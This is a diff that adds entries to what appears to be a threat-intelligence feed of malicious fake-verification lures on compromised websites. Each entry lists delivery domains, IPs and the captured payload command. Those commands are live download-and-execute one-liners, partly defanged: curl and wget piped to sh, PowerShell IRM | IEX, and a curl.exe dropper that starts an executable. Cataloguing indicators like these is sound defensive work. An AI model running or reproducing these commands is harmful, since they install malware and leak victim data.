@@ -240,5 +240,146 @@
     ],
     "ReportId": "cmxdenn9z000h0omlqqwybw3a",
     "ScannedAt": "2026-12-07T15:08:25.151000+00:00"
+  },
+  {
+    "UrlDomain": "app.supportive.lt",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app",
+      "2fapp.supportive.lt"
+    ],
+    "PayloadUrl": [
+      "https://script-six-tawny.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win",
+      "https://script-six-tawny.vercel.app/mac"
+    ],
+    "IP": [
+      "65.109.175.63"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=eeecc9c1-da27-4d7a-a6f1-39cd13d4630a&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fapp.supportive.lt%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T15%3A47%3A42.487Z&lastShellAt=2026-12-07T15%3A47%3A42.487Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/lin"
+    ],
+    "ReportId": "cmxdg32xg00u00omlgz5hagoy",
+    "ScannedAt": "2026-12-07T15:48:24.918000+00:00"
+  },
+  {
+    "UrlDomain": "1738armacost.com",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app"
+    ],
+    "PayloadUrl": [
+      "https://script-six-tawny.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win",
+      "https://script-six-tawny.vercel.app/mac"
+    ],
+    "IP": [
+      "198.23.57.168"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=242d589b-c543-4dae-8212-00d9a4d0648c&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2F1738armacost[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T15%3A45%3A04.332Z&lastShellAt=2026-12-07T15%3A45%3A04.332Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/lin"
+    ],
+    "ReportId": "cmxdfzo6w00st0omlp12uw0kc",
+    "ScannedAt": "2026-12-07T15:45:45.854000+00:00"
+  },
+  {
+    "UrlDomain": "tienphongmientrung.com",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "222.255.167.54"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmxdfuu0300mc0oml3kxet0or",
+    "ScannedAt": "2026-12-07T15:42:00.090000+00:00"
+  },
+  {
+    "UrlDomain": "collingsmedia.com.au",
+    "DeliveryUrl": [
+      "hy09jzch.bulanimlek.fun"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "151.101.2.159"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hy09jzch[.]bulanimlek[.]fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxdfu1f000lp0omlkdsf8cfv",
+    "ScannedAt": "2026-12-07T15:41:23.023000+00:00"
+  },
+  {
+    "UrlDomain": "www.staimmgt.ac.id",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "192.250.235.218"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxdfpc5500f00omlsbmkz1wt",
+    "ScannedAt": "2026-12-07T15:37:43.650000+00:00"
+  },
+  {
+    "UrlDomain": "backonys.lt",
+    "DeliveryUrl": [
+      "fastly.jsdelivr.net"
+    ],
+    "PayloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
+      "https://fastly.jsdelivr.net/g"
+    ],
+    "IP": [
+      "85.187.142.74"
+    ],
+    "Related": [
+      {
+        "Value": "https://gist.github.com/ee4d757d2ff071ee8da9",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
+    "ResolvedDownloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
+    ],
+    "ReportId": "cmxdfhkjb005c0omlmfua0gf4",
+    "ScannedAt": "2026-12-07T15:31:41.330000+00:00"
   }
 ]
